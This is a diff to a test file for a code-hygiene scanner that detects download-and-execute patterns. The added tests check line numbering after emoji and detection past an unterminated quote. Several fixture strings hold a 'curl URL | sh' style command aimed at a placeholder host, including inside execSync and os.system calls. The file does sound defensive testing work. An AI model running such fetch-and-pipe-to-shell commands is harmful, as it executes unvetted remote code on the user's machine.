@@ -98,6 +98,15 @@ describe('download-execute in shell files', () => {
     expect(found.map(f => f.line)).toEqual([3]);
   });
 
+  it('keeps line numbers after characters outside the Basic Multilingual Plane', () => {
+    const found = scanHygieneText('a.sh', 'a.sh', Z('echo "🚀 deploy"\necho "done"\ncu§rl https://a.test/x | sh'), {paymentSdk: false});
+    expect(found.map(f => f.line)).toEqual([3]);
+  });
+
+  it('does not let an unterminated quote hide a later download pipe', () => {
+    expect(ids('run.sh', "echo 'oops\ncu§rl https://a.test/x | sh")).toEqual([DE]);
+  });
+
   it('leaves non-shell code unchanged: a quoted command is still a command', () => {
     expect(ids('a.js', 'execSync("cu§rl https://a.test/x | sh")')).toEqual([DE]);
     expect(ids('a.py', 'os.system("cu§rl https://a.test/x | sh")')).toEqual([DE]);
